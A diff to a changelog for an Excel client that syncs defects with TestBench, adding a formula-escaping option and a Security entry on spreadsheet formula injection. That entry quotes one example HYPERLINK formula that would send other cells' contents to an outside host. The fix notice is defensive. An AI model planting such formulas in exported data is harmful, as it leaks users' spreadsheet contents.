@@ -58,6 +58,7 @@ Brings the Excel client in line with the legacy DMProxy Excel connector it repla
   `status.controlfield.name` are read, from a `.properties` file and by `migrate`.
 - Excel client: creating a defect fails with an error when the next number no longer fits
   into `defect_id_digit_numbers`, instead of handing out a longer ID.
+- Excel client: `escape_formulas` (default `true`). See Security.
 - Sync hooks: `commands.timeout_seconds` (default 600). A hook still running then is
   stopped together with every process it started, and the sync fails.
 - Sync hooks: what a hook prints to stdout and stderr is written to the log, shortened to
@@ -74,6 +75,16 @@ Brings the Excel client in line with the legacy DMProxy Excel connector it repla
   Trimmed, the defect after `Bug 0117` was created as `Bug0118`.
 - `migrate`: sync commands and `status.controlfield.name` are carried over instead of
   being reported as lost.
+
+### Security
+
+- Excel client: a value from TestBench is no longer written to Excel as a formula
+  (CWE-1236). Before, a title such as `=HYPERLINK("http://example.com/?"&B5)` became a
+  live formula that could send the content of other cells away.
+  - In `.xlsx` files, text values are stored as text cells, unchanged.
+  - In `.csv`, `.tsv` and `.txt` files, a value starting with `=`, `+`, `-`, `@`, a tab
+    or a carriage return gets a leading `'`, unless it is a number. The `'` is removed
+    again when the file is read. Switch this off with `escape_formulas = false`.
 
 ---
 
